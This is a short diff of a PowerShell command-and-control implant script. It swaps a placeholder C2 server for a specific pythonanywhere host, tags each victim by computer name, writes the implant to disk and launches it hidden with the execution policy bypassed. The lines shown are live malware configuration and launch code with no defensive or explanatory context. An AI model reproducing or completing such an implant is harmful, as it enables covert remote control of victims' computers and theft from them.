@@ -1,5 +1,5 @@
 # Config
-$C2Server = "yourusername.pythonanywhere.com"
+$C2Server = "lorax555.pythonanywhere.com"
 $C2Port = 80
 $VictimID = "victim-$env:COMPUTERNAME"
 $CheckinInterval = 30
@@ -65,4 +65,5 @@ while (`$true) {
 Set-Content -Path $ImplantPath -Value $ImplantScript
 
 # Run implant
+
 powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command $ImplantScript
